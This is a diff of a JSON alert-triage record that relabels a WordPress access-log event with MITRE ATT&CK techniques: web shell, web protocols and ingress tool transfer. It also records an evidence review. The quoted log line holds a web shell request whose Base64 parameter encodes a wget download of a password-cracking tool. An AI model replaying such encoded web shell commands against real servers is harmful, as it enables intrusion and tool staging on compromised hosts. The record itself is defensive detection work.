@@ -1,21 +1,55 @@
 {
   "event_id": "9db672e47b12fcb4592dcf67cf0b77f61d740d112935f4d6af2e24e89fe1eeae",
   "alert_id": "9db672e47b12fcb4592dcf67cf0b77f61d740d112935f4d6af2e24e89fe1eeae",
-  "status": "suggested",
+  "status": "supported",
   "techniques": [
     {
+      "id": "T1505.003",
+      "name": "Web Shell",
+      "reason": "The request invokes the uploaded PHP endpoint with an encoded command. This is use of the existing web shell.",
       "evidence": [
         {
           "field": "event_message",
-          "quote": "GET /wp-content/uploads/2022/01/yqagisjaqe-1642509481.8663.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506717 \"-\" \"python-requests/2.27.1\""
+          "quote": "/wp-content/uploads/2022/01/yqagisjaqe-1642509481.8663.php"
+        },
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
         }
-      ],
-      "id": "T1190",
-      "reason": "The request targets a PHP file in a public uploads directory with a suspicious query string, consistent with attempts to exploit a public-facing web application, such as accessing a webshell or exploiting a vulnerable script.",
-      "name": "Exploit Public-Facing Application"
+      ]
+    },
+    {
+      "id": "T1071.001",
+      "name": "Web Protocols",
+      "reason": "The HTTP query parameter carries a command to the remote shell. Decoding the parameter identifies the requested operation.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "HTTP/1.1"
+        }
+      ]
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "reason": "The decoded request directs the compromised host to download an external tool archive. The server access log establishes the request, not completion of the transfer.",
+      "evidence": [
+        {
+          "field": "event_message",
+          "quote": "wp_meta=WyJ3Z2V0IiwgIm"
+        },
+        {
+          "field": "event_message",
+          "quote": "NoY3JhY2svYXJjaGl"
+        }
+      ]
     }
   ],
-  "note": "The alert shows an HTTP GET request for a PHP file in the uploads directory of a WordPress site, with a suspicious query string and a user agent of 'python-requests/2.27.1'. The file name 'yqagisjaqe-1642509481.8663.php' and the context suggest a possible attempt to access a potentially malicious or webshell PHP file. However, there is no direct evidence of exploitation (such as a successful command execution or file modification), only an access attempt. The context is limited to a single web request; there is no confirmation of compromise or exploitation, only that a suspicious file was accessed.",
+  "note": "URL and Base64 decoding of the captured parameter identifies the requested command. HTTP status records the web response and does not establish command success.",
   "calls": [
     {
       "attempt": 1,
@@ -118,7 +152,7 @@
       "latency_seconds": 2.611
     }
   ],
-  "review_status": "pending_human_review",
+  "review_status": "evidence_reviewed",
   "is_ground_truth": false,
   "input_sha256": "4875c16494b30079eebb2d85a42d0494543c4a997637a550c72d37acb07b916a",
   "started_at": "2026-11-08T03:29:30.603521+00:00",
@@ -178,5 +212,34 @@
   "review_candidates": [
     "T1190"
   ],
-  "latency_seconds": 10.456
+  "latency_seconds": 10.456,
+  "model_assessment": {
+    "status": "suggested",
+    "techniques": [
+      {
+        "evidence": [
+          {
+            "field": "event_message",
+            "quote": "GET /wp-content/uploads/2022/01/yqagisjaqe-1642509481.8663.php?wp_meta=WyJ3Z2V0IiwgImh0dHBzOi8vZ2l0aHViLmNvbS9haXQtYWVjaWQvd3BoYXNoY3JhY2svYXJjaGl2ZS9yZWZzL3RhZ3MvdjAuMS50YXIuZ3oiXQ%3D%3D HTTP/1.1\" 200 506717 \"-\" \"python-requests/2.27.1\""
+          }
+        ],
+        "id": "T1190",
+        "reason": "The request targets a PHP file in a public uploads directory with a suspicious query string, consistent with attempts to exploit a public-facing web application, such as accessing a webshell or exploiting a vulnerable script.",
+        "name": "Exploit Public-Facing Application"
+      }
+    ],
+    "note": "The alert shows an HTTP GET request for a PHP file in the uploads directory of a WordPress site, with a suspicious query string and a user agent of 'python-requests/2.27.1'. The file name 'yqagisjaqe-1642509481.8663.php' and the context suggest a possible attempt to access a potentially malicious or webshell PHP file. However, there is no direct evidence of exploitation (such as a successful command execution or file modification), only an access attempt. The context is limited to a single web request; there is no confirmation of compromise or exploitation, only that a suspicious file was accessed."
+  },
+  "evidence_review": {
+    "reviewer": "OpenAI Codex",
+    "reviewed_on": "2026-12-03",
+    "observations": [
+      "/wp-content/uploads/2022/01/yqagisjaqe-1642509481.8663.php",
+      "wp_meta=WyJ3Z2V0IiwgIm",
+      "NoY3JhY2svYXJjaGl"
+    ],
+    "ait_event_labels": [
+      "webshell_cmd"
+    ]
+  }
 }
